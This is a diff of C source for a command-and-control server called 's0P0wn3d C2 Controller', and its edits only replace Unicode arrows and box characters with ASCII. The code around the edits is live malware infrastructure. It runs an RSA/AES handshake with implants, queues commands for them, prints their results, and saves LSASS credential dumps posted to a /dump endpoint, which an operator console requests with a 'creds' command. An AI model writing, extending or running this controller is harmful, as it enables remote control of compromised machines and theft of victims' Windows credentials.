@@ -226,7 +226,7 @@ static void handle_request(int client_fd, const char *client_addr)
     /* ── GET /key ──────────────────────────────────────────────────── */
     if (strcmp(req.method, "GET") == 0 && strcmp(req.path, EP_KEY) == 0) {
         snprintf(response_body, sizeof(response_body), "%s", g_crypto.pub_pem_b64);
-        printf("[controller] %s → GET /key\n", client_addr);
+        printf("[controller] %s -> GET /key\n", client_addr);
 
     /* ── POST /handshake ───────────────────────────────────────────── */
     } else if (strcmp(req.method, "POST") == 0 && strcmp(req.path, EP_HANDSHAKE) == 0) {
@@ -250,7 +250,7 @@ static void handle_request(int client_fd, const char *client_addr)
                          "{\"status\":\"error\",\"msg\":\"rsa_decrypt_failed\"}");
             } else {
                 int idx = store_session_key("pending", session_key, session_key_len);
-                printf("[controller] %s → POST /handshake (key idx=%d)\n", client_addr, idx);
+                printf("[controller] %s -> POST /handshake (key idx=%d)\n", client_addr, idx);
                 snprintf(response_body, sizeof(response_body), "{\"status\":\"ok\"}");
             }
         }
@@ -281,7 +281,7 @@ static void handle_request(int client_fd, const char *client_addr)
 
             free(json_str);
             cJSON_Delete(root);
-            printf("[controller] %s → GET /ping (cmd: \"%s\" seq: %d)\n",
+            printf("[controller] %s -> GET /ping (cmd: \"%s\" seq: %d)\n",
                    client_addr, qcmd.cmd, qcmd.seq);
         } else {
             int key_idx = -1;
@@ -329,22 +329,22 @@ static void handle_request(int client_fd, const char *client_addr)
                 session_touch(session);
                 session_record(session, "(result)", output, seq);
 
-                printf("[controller] %s → POST /result [session: %s, seq: %d]\n",
+                printf("[controller] %s -> POST /result [session: %s, seq: %d]\n",
                        client_addr, session, seq);
-                printf("  ┌─ output ─────────────────────────────────────\n");
+                printf("  +-- output ----------------------------------------\n");
                 const char *p = output;
                 while (*p) {
                     const char *nl = strchr(p, '\n');
                     size_t line_len = nl ? (size_t)(nl - p) : strlen(p);
                     if (line_len > 120) line_len = 120;
-                    printf("  │ %.*s\n", (int)line_len, p);
+                    printf("  | %.*s\n", (int)line_len, p);
                     p = nl ? nl + 1 : p + line_len;
                 }
-                printf("  └──────────────────────────────────────────────\n");
+                printf("  +-------------------------------------------------\n");
                 cJSON_Delete(root);
             }
         } else {
-            printf("[controller] %s → POST /result [decrypt failed]\n", client_addr);
+            printf("[controller] %s -> POST /result [decrypt failed]\n", client_addr);
         }
 
         snprintf(response_body, sizeof(response_body), "{\"status\":\"ok\"}");
@@ -376,7 +376,7 @@ static void handle_request(int client_fd, const char *client_addr)
                 free(decoded);
                 /* Save to file */
                 if (save_dump(dump_buf, dump_len, "agent") == 0) {
-                    printf("[controller] %s → POST /dump: %zu bytes saved\n",
+                    printf("[controller] %s -> POST /dump: %zu bytes saved\n",
                            client_addr, dump_len);
                 }
                 snprintf(response_body, sizeof(response_body),
@@ -526,12 +526,12 @@ int main(void)
     pthread_detach(srv_thread);
 #endif
 
-    printf("╔══════════════════════════════════════════════════════════╗\n");
-    printf("║   s0P0wn3d C2 Controller — M5 (Extended)                ║\n");
-    printf("╚══════════════════════════════════════════════════════════╝\n");
+    printf("+==========================================================+\n");
+    printf("|   s0P0wn3d C2 Controller -- M5 (Extended)                |\n");
+    printf("+==========================================================+\n");
     printf("[controller] listening on 0.0.0.0:%d\n", C2_PORT);
     printf("[controller] crypto: RSA-2048-OAEP + AES-256-CBC\n");
-    printf("[controller] creds:  LSASS dump → dumps/lsass_*.bin\n");
+    printf("[controller] creds:  LSASS dump -> dumps/lsass_*.bin\n");
     printf("[controller] type 'help' for commands\n\n");
 
     char line[MAX_CMD_LEN + MAX_ARGS_LEN];
@@ -572,7 +572,7 @@ int main(void)
             if (s) {
                 int seq = session_next_seq(s->id);
                 queue_command(CMD_CREDS, "", seq);
-                printf("[controller] queued: creds (LSASS dump) → %s (seq %d)\n", s->id, seq);
+                printf("[controller] queued: creds (LSASS dump) -> %s (seq %d)\n", s->id, seq);
             } else {
                 queue_command(CMD_CREDS, "", 1);
                 printf("[controller] queued: creds (LSASS dump) (no session yet)\n");
